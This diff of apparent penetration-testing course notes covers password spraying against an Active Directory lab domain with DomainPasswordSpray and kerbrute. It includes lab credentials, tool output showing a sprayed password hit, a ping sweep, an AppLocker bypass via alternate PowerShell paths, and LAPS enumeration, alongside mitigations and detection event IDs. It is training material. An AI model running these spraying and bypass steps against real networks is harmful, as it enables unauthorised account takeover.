@@ -753,3 +753,231 @@ grep -i "^s" /opt/jsmith.txt > Susers.txt # Filtra users que mepiecen con s o S
 ```shell
 kerbrute passwordspray -d inlanefreight.local --dc 172.16.5.5  Susers.txt "Welcome1"
 ```
+# Internal Password Spraying - from Windows
+
+#### Using DomainPasswordSpray.ps1
+
+```powershell
+Import-Module .\DomainPasswordSpray.ps1
+Invoke-DomainPasswordSpray -Password Welcome1 -OutFile spray_success -ErrorAction SilentlyContinue
+```
+## Mitigations
+
+Several steps can be taken to mitigate the risk of password spraying attacks. While no single solution will entirely prevent the attack, a defense-in-depth approach will render password spraying attacks extremely difficult.
+
+| Technique                                    | Description                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        |
+| -------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `Multi-factor Authentication`                | Multi-factor authentication can greatly reduce the risk of password spraying attacks. Many types of multi-factor authentication exist, such as push notifications to a mobile device, a rotating One Time Password (OTP) such as Google Authenticator, RSA key, or text message confirmations. While this may prevent an attacker from gaining access to an account, certain multi-factor implementations still disclose if the username/password combination is valid. It may be possible to reuse this credential against other exposed services or applications. It is important to implement multi-factor solutions with all external portals. |
+| `Restricting Access`                         | It is often possible to log into applications with any domain user account, even if the user does not need to access it as part of their role. In line with the principle of least privilege, access to the application should be restricted to those who require it.                                                                                                                                                                                                                                                                                                                                                                              |
+| `Reducing Impact of Successful Exploitation` | A quick win is to ensure that privileged users have a separate account for any administrative activities. Application-specific permission levels should also be implemented if possible. Network segmentation is also recommended because if an attacker is isolated to a compromised subnet, this may slow down or entirely stop lateral movement and further compromise.                                                                                                                                                                                                                                                                         |
+| `Password Hygiene`                           | Educating users on selecting difficult to guess passwords such as passphrases can significantly reduce the efficacy of a password spraying attack. Also, using a password filter to restrict common dictionary words, names of months and seasons, and variations on the company's name will make it quite difficult for an attacker to choose a valid password for spraying attempts.                                                                                                                                                                                                                                                             |
+In the Domain Controller’s security log, many instances of event ID [4625: An account failed to log on](https://docs.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4625) over a short period may indicate a password spraying attack.
+
+>[!Important]
+>A more savvy attacker may avoid SMB password spraying and instead target LDAP. Organizations should also monitor event ID [4771: Kerberos pre-authentication failed](https://docs.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4771), which may indicate an LDAP password spraying attempt. To do so, they will need to enable Kerberos logging. This [post](https://www.hub.trimarcsecurity.com/post/trimarc-research-detecting-password-spraying-with-security-event-auditing) details research around detecting password spraying using Windows Security Event Logging.
+## Exercise
+
+### Using the examples shown in this section, find a user with the password Winter2022. Submit the username as the answer.
+
+
+
+```shell
+xfreerdp /v:10.129.110.143 /u:htb-student /p:'Academy_student_AD!' /d:INLANEFREIGHT.LOCAL /cert:ignore +clipboard
+```
+
+```cmd
+for /L %i in (1 1 254) do ping 172.16.5.%i -n 1 -w 100 | find "Reply"
+```
+
+```powershell
+cd C:\Tools
+Import-Module DomainPasswordSpray.ps1
+Invoke-DomainPasswordSpray -Password Winter2022
+
+[*] Now creating a list of users to spray...
+
+[*] The smallest lockout threshold discovered in the domain is 5 login attempts.
+
+[*] Removing disabled users from list.
+
+[*] There are 2940 total users found.
+
+[*] Removing users within 1 attempt of locking out from list.
+
+[*] Created a userlist containing 2940 users gathered from the current user's domain
+
+Cannot index into a null array.
+
+At C:\Tools\DomainPasswordSpray.ps1:538 char:5
+
++ $lockObservationWindow_attr = $DomainEntry.Properties['lockoutObs ...
+
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
++ CategoryInfo : InvalidOperation: (:) [], RuntimeException
+
++ FullyQualifiedErrorId : NullArray
+
+  
+
+Method invocation failed because [System.String] does not contain a method named 'ConvertLargeIntegerToInt64'.
+
+At C:\Tools\DomainPasswordSpray.ps1:539 char:5
+
++ $observation_window = $DomainEntry.ConvertLargeIntegerToInt64($lo ...
+
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
++ CategoryInfo : InvalidOperation: (:) [], RuntimeException
+
++ FullyQualifiedErrorId : MethodNotFound
+
+  
+
+[*] The domain password policy observation window is set to minutes.
+
+[*] Setting a minute wait in between sprays.
+
+  
+
+Confirm Password Spray
+
+Are you sure you want to perform a password spray against 2940 accounts?
+
+[Y] Yes [N] No [?] Help (default is "Y"): Y
+
+[*] Password spraying has begun with 1 passwords
+
+[*] This might take a while depending on the total number of users
+
+[*] Now trying password Winter2022 against 2940 users. Current time is 11:56 AM
+
+[*] Writing successes to
+
+[*] SUCCESS! User:dbranch Password:Winter2022
+
+121 of 2940 users tested
+```
+# Enumerating Security Controls
+
+After gaining a foothold, we could use this access to get a feeling for the defensive state of the hosts, enumerate the domain further now that our visibility is not as restricted, and, if necessary, work at "living off the land" by using tools that exist natively on the hosts. It is important to understand the security controls in place in an organization as the products in use can affect the tools we use for our AD enumeration, as well as exploitation and post-exploitation.
+## Windows Defender
+
+Windows Defender (or [Microsoft Defender](https://en.wikipedia.org/wiki/Microsoft_Defender) after the Windows 10 May 2020 Update) has greatly improved over the years and, by default, will block tools such as `PowerView`. There are ways to bypass these protections. These ways will be covered in other modules. We can use the built-in PowerShell cmdlet [Get-MpComputerStatus](https://docs.microsoft.com/en-us/powershell/module/defender/get-mpcomputerstatus?view=win10-ps) to get the current Defender status. Here, we can see that the `RealTimeProtectionEnabled` parameter is set to `True`, which means Defender is enabled on the system.
+#### Checking the Status of Defender with Get-MpComputerStatus
+
+```cmd
+C:\htb> Get-MpComputerStatus
+
+AMEngineVersion                 : 1.1.17400.5
+AMProductVersion                : 4.10.14393.0
+AMServiceEnabled                : True
+AMServiceVersion                : 4.10.14393.0
+AntispywareEnabled              : True
+AntispywareSignatureAge         : 1
+AntispywareSignatureLastUpdated : 9/2/2020 11:31:50 AM
+AntispywareSignatureVersion     : 1.323.392.0
+AntivirusEnabled                : True
+AntivirusSignatureAge           : 1
+AntivirusSignatureLastUpdated   : 9/2/2020 11:31:51 AM
+AntivirusSignatureVersion       : 1.323.392.0
+BehaviorMonitorEnabled          : False
+ComputerID                      : 07D23A51-F83F-4651-B9ED-110FF2B83A9C
+ComputerState                   : 0
+FullScanAge                     : 4294967295
+FullScanEndTime                 :
+FullScanStartTime               :
+IoavProtectionEnabled           : False
+LastFullScanSource              : 0
+LastQuickScanSource             : 2
+NISEnabled                      : False
+NISEngineVersion                : 0.0.0.0
+NISSignatureAge                 : 4294967295
+NISSignatureLastUpdated         :
+NISSignatureVersion             : 0.0.0.0
+OnAccessProtectionEnabled       : False
+QuickScanAge                    : 0
+QuickScanEndTime                : 9/3/2020 12:50:45 AM
+QuickScanStartTime              : 9/3/2020 12:49:49 AM
+RealTimeProtectionEnabled       : True
+RealTimeScanDirection           : 0
+PSComputerName                  :
+```
+
+## AppLocker
+
+An application whitelist is a list of approved software applications or executables that are allowed to be present and run on a system. The goal is to protect the environment from harmful malware and unapproved software that does not align with the specific business needs of an organization. [AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) is Microsoft's application whitelisting solution and gives system administrators control over which applications and files users can run.
+
+t is common for organizations to block cmd.exe and PowerShell.exe and write access to certain directories, but this can all be bypassed. Organizations also often focus on blocking the `PowerShell.exe` executable, but forget about the other [PowerShell executable locations](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations) such as `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` or `PowerShell_ISE.exe`.
+
+We can see that this is the case in the `AppLocker` rules shown below. All Domain Users are disallowed from running the 64-bit PowerShell executable located at:
+`%SystemRoot%\system32\WindowsPowerShell\v1.0\powershell.exe`
+
+So, we can merely call it from other locations. Sometimes, we run into more stringent `AppLocker` policies that require more creativity to bypass. These ways will be covered in other modules.
+#### Using Get-AppLockerPolicy cmdlet
+
+```powershell
+Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections
+```
+
+## PowerShell Constrained Language Mode
+
+PowerShell [Constrained Language Mode](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) locks down many of the features needed to use PowerShell effectively, such as blocking COM objects, only allowing approved .NET types, XAML-based workflows, PowerShell classes, and more. We can quickly enumerate whether we are in Full Language Mode or Constrained Language Mode.
+#### Enumerating Language Mode
+
+```powershell
+$ExecutionContext.SessionState.LanguageMode
+```
+## LAPS
+
+The Microsoft [Local Administrator Password Solution (LAPS)](https://www.microsoft.com/en-us/download/details.aspx?id=46899) is used to randomize and rotate local administrator passwords on Windows hosts and prevent lateral movement. We can enumerate what domain users can read the LAPS password set for machines with LAPS installed and what machines do not have LAPS installed. The [LAPSToolkit](https://github.com/leoloobeek/LAPSToolkit) greatly facilitates this with several functions. One is parsing `ExtendedRights` for all computers with LAPS enabled. This will show groups specifically delegated to read LAPS passwords, which are often users in protected groups. An account that has joined a computer to a domain receives `All Extended Rights` over that host, and this right gives the account the ability to read passwords. Enumeration may show a user account that can read the LAPS password on a host. This can help us target specific AD users who can read LAPS passwords.
+#### Using Find-LAPSDelegatedGroups
+
+```powershell
+Find-LAPSDelegatedGroups
+---
+OrgUnit                                                                Delegated Groups
+-------                                                                ----------------
+OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                                   INLANEFREIGHT\Domain Admins
+OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                                   INLANEFREIGHT\LAPS Admins
+OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL                              INLANEFREIGHT\Domain Admins
+OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL                              INLANEFREIGHT\LAPS Admins
+OU=Web Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                    INLANEFREIGHT\Domain Admins
+OU=Web Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                    INLANEFREIGHT\LAPS Admins
+OU=SQL Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                    INLANEFREIGHT\Domain Admins
+OU=SQL Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                    INLANEFREIGHT\LAPS Admins
+OU=File Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                   INLANEFREIGHT\Domain Admins
+OU=File Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                   INLANEFREIGHT\LAPS Admins
+OU=Contractor Laptops,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL        INLANEFREIGHT\Domain Admins
+OU=Contractor Laptops,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL        INLANEFREIGHT\LAPS Admins
+OU=Staff Workstations,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL        INLANEFREIGHT\Domain Admins
+OU=Staff Workstations,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL        INLANEFREIGHT\LAPS Admins
+OU=Executive Workstations,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL    INLANEFREIGHT\Domain Admins
+OU=Executive Workstations,OU=Workstations,DC=INLANEFREIGHT,DC=LOCAL    INLANEFREIGHT\LAPS Admins
+OU=Mail Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                   INLANEFREIGHT\Domain Admins
+OU=Mail Servers,OU=Servers,DC=INLANEFREIGHT,DC=LOCAL                   INLANEFREIGHT\LAPS Admins
+```
+The `Find-AdmPwdExtendedRights` checks the rights on each computer with LAPS enabled for any groups with read access and users with "All Extended Rights." Users with "All Extended Rights" can read LAPS passwords and may be less protected than users in delegated groups, so this is worth checking for.
+#### Using Find-AdmPwdExtendedRights
+
+```powershell
+Find-AdmPwdExtendedRights
+
+ComputerName                Identity                    Reason
+------------                --------                    ------
+EXCHG01.INLANEFREIGHT.LOCAL INLANEFREIGHT\Domain Admins Delegated
+EXCHG01.INLANEFREIGHT.LOCAL INLANEFREIGHT\LAPS Admins   Delegated
+SQL01.INLANEFREIGHT.LOCAL   INLANEFREIGHT\Domain Admins Delegated
+SQL01.INLANEFREIGHT.LOCAL   INLANEFREIGHT\LAPS Admins   Delegated
+WS01.INLANEFREIGHT.LOCAL    INLANEFREIGHT\Domain Admins Delegated
+WS01.INLANEFREIGHT.LOCAL    INLANEFREIGHT\LAPS Admins   Delegated
+```
+#### Using Get-LAPSComputers
+
+We can use the `Get-LAPSComputers` function to search for computers that have LAPS enabled when passwords expire, and even the randomized passwords in cleartext if our user has access.
+
+```powershell
+
+```
+
+# Credentialed Enumeration - from Linux
